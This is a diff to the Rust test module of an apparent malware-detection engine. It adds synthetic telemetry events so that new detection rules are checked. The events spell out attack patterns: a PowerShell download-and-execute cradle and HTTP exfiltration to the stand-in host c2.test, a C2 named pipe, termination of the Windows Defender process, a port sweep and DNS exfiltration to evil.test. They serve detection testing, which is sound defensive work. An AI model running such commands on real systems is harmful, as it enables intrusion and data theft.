@@ -212,7 +212,7 @@ mod tests {
     #[test]
     fn embedded_rules_parse_and_detect_ransomware_lolbins() {
         let rules = load_rules(None);
-        assert!(rules.len() >= 65);
+        assert!(rules.len() >= 71);
         let unique_ids: std::collections::BTreeSet<&str> =
             rules.iter().map(|r| r.id.as_str()).collect();
         assert_eq!(unique_ids.len(), rules.len());
@@ -413,6 +413,31 @@ mod tests {
                 "http POST http://c2.test/exfil ; auth=Bearer; cookie=sid=1",
                 TelemetrySource::HostNetworkSink,
             ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "ps-scriptblock: Invoke-Expression (New-Object Net.WebClient).DownloadString('http://c2.test/p')",
+                TelemetrySource::GuestEtw,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::FileWrite,
+                r"named-pipe: \\.\pipe\kinedex_c2_pipe",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                r"process-stop: pid=777 C:\ProgramData\Microsoft\Windows Defender\Platform\MsMpEng.exe",
+                TelemetrySource::GuestEtw,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::NetworkConnection,
+                "port-sweep: 6 distinct network targets/channels probed (p1, p2, p3, p4, p5, p6)",
+                TelemetrySource::HostNetworkSink,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::NetworkConnection,
+                "dns-exfil: 616263.evil.test -> decoded='abc'",
+                TelemetrySource::HostNetworkSink,
+            ),
         ];
 
         let findings = evaluate_dynamic_rules(&rules, &events);
@@ -455,6 +480,11 @@ mod tests {
         assert!(ids.contains(&"KDX-DYN-061"));
         assert!(ids.contains(&"KDX-DYN-065"));
         assert!(ids.contains(&"KDX-NET-008"));
+        assert!(ids.contains(&"KDX-DYN-066"));
+        assert!(ids.contains(&"KDX-DYN-067"));
+        assert!(ids.contains(&"KDX-DYN-068"));
+        assert!(ids.contains(&"KDX-NET-009"));
+        assert!(ids.contains(&"KDX-NET-010"));
         let vss = findings
             .iter()
             .find(|f| f.rule_id == "KDX-DYN-004")
